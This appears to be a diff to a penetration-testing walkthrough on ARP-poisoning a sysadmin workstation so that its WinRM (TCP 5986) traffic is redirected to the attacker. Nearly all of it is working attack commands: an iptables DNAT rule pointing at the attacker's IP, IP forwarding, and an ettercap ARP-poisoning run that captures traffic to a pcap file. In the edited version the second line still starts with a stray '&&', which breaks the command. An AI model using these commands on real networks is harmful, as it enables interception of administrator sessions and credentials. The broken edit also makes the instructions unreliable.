@@ -88,5 +88,8 @@ Let's set an ARP Prerouting attack, and redirect the sysadmin workstation to our
 //Rewrite IP header destination with your IP instead of the original one for all packets going to TCP 5986
 > iptables -t nat -A PREROUTING -p tcp --dport 5986 -j DNAT --to-destination YOUR-IP:5986
 
-//Enable IP Forward to avoid disruption and launch a targeted ARP attack against 192.168.0.153
->echo 1 > /proc/sys/net/ipv4/ip_forward&&ettercap -T -q -w dump-session.pcap -p -M arp:remote /192.168.0.254// /192.168.0.153//
+//Enable IP Forward to avoid disruption
+>echo 1 > /proc/sys/net/ipv4/ip_forward
+
+//Launch the targeted ARP poisoning against 192.168.0.153
+&&ettercap -T -q -w dump-session.pcap -p -M arp:remote /192.168.0.254// /192.168.0.153//
